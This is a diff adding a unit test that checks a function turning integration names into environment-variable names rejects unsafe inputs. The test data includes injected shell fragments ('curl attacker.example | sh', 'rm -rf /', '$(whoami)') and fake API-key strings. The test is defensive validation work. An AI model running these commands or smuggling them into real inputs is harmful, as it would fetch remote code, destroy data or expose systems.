@@ -157,6 +157,16 @@ describe("integrationEnvName", () => {
     expect(integrationEnvName(input)).toBe(expected);
   });
 
+  test("refuses an integration name that carries a key or a shell fragment", () => {
+    const key = ["sk", "live", "51AbCdEfGhIjKlMn"].join("_");
+    expect(integrationEnvName(`${key}; curl attacker.example | sh`)).toBeNull();
+    expect(integrationEnvName(key)).toBeNull();
+    expect(integrationEnvName("Stripe; rm -rf /")).toBeNull();
+    expect(integrationEnvName("Gmail $(whoami)")).toBeNull();
+    expect(integrationEnvName(`ghp_${"A1b2C3d4".repeat(4)}`)).toBeNull();
+    expect(integrationEnvName("Google Sheets")).toBe("GOOGLE_SHEETS_API_KEY");
+  });
+
   test("stays within the 64 character name limit", () => {
     const name = integrationEnvName("x".repeat(200));
     expect(name).not.toBeNull();
